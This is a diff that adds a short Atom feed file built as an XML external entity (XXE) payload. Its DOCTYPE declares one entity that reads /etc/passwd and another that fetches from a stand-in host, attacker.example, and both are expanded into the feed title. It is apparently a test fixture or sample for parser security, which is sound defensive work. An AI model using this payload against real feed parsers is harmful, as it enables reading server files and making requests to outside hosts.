@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE feed [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "http://attacker.example/x">
+]>
+<feed xmlns="http://www.w3.org/2005/Atom">
+  <title>&secret;&remote;</title>
+</feed>
